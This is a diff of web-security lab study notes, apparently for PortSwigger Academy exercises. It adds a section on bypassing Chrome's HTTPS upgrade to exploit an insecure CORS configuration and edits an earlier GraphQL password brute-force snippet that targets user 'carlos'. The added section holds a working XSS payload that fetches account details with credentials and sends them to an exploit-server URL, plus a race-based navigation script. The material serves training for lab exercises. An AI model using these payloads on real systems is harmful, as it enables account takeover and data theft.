@@ -2708,7 +2708,7 @@ Cookie: session=2ybmTxFLPlisA6GZvcw22Mvc29jYVuJm
 copy(`123456,password,12345678,qwerty,123456789,12345,1234,111111,1234567,dragon,123123,baseball,abc123,football,monkey,letmein,shadow,master,666666,qwertyuiop,123321,mustang,1234567890,michael,654321,superman,1qaz2wsx,7777777,121212,000000,qazwsx,123qwe,killer,trustno1,jordan,jennifer,zxcvbnm,asdfgh,hunter,buster,soccer,harley,batman,andrew,tigger,sunshine,iloveyou,2000,charlie,robert,thomas,hockey,ranger,daniel,starwars,klaster,112233,george,computer,michelle,jessica,pepper,1111,zxcvbn,555555,11111111,131313,freedom,777777,pass,maggie,159753,aaaaaa,ginger,princess,joshua,cheese,amanda,summer,love,ashley,nicole,chelsea,biteme,matthew,access,yankees,987654321,dallas,austin,thunder,taylor,matrix,mobilemail,mom,monitor,monitoring,montana,moon,moscow`.split(',').map((element,index)=>`
 bruteforce$index:login(input:{password: "$password", username: "carlos"}) {
         token
-        success
+        **success**
     }
 `.replaceAll('$index',index).replaceAll('$password',element)).join('\n'));console.log("The query has been copied to your clipboard.");
 ```  
@@ -2801,6 +2801,46 @@ Origin: http://subdomain.TARGET.NET
 ![CORS-NULL trusted](images/CORS-NULL.png)  
 
 [PortSwigger Lab: CORS vulnerability with trusted null origin](https://portswigger.net/web-security/cors/lab-null-origin-whitelisted-attack)  
+
+## Avoiding HTTPS Upgrade
+
+> Just like the `Trusted Insecure Protocols` section, identify the AJAX that passes creds 
+> Identify the CORS insecure configuration by identifying the response containing `Access-Control-Allow-Credentials` and resubmit it with acustom `Orgin` header
+
+If you observe the vulnerable CORS allowing an an HTTP subdomain it may be vulnerable to MITM attacks, if the subdomain sends `X-Frame-Options: SAMEORIGIN`
+
+![Screenshot From 2026-12-23 20-06-07.png](images/Screenshot From 2026-12-23 20-06-07.png)
+
+That means we can't frame it in a page with `<iframe>` it must be loaded as a top level page which Chrome's HTTPS upgrade blocks.
+
+```
+
+< script >
+    var xss = "http://stock.YOUR-LAB-ID.web-security-academy.net/?productId=4<script>var req = new XMLHttpRequest(); req.onload = reqListener; req.open('get','https://YOUR-LAB-ID.web-security-academy.net/accountDetails',true); req.withCredentials = true;req.send();function reqListener() {location='https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/log?key='%2bthis.responseText; };%3c/script>&storeId=1";
+if (window == top && location.search == '?race') {
+    var f = document.createElement('iframe');
+    f.src = '/exploit?a';
+    document.documentElement.appendChild(f);
+    onload = function() {
+        setTimeout(function() {
+            f.onload = function() {
+                f.onload = null;
+                location = xss;
+                f.contentWindow.history.back();
+            };
+            f.contentWindow.location = '/exploit?b';
+        }, 50);
+    };
+} else if (window == top) {
+    var w = window.open(xss);
+    setTimeout(function() {
+        w.location = '/exploit?race';
+    }, 3000);
+}
+```
+The previous script exploits how Chrome tracks URLs that failed to upgrade to HTTPS. First, `window.open(xss)` opens a popup to the stock page. Chrome blocks the load but records the failed upgrade. After three seconds, the exploit page navigates the popup to `/exploit?race`, so your script runs in the popup again.
+
+The script loads an iframe, then navigates it to a second URL. This gives the iframe a history entry to go back to. The popup then navigates to the payload URL and immediately calls `history.back()` in the iframe. Chrome sees a pending back navigation for a URL that already failed. It skips the HTTPS upgrade and loads the stock page over HTTP.
   
 -----
 
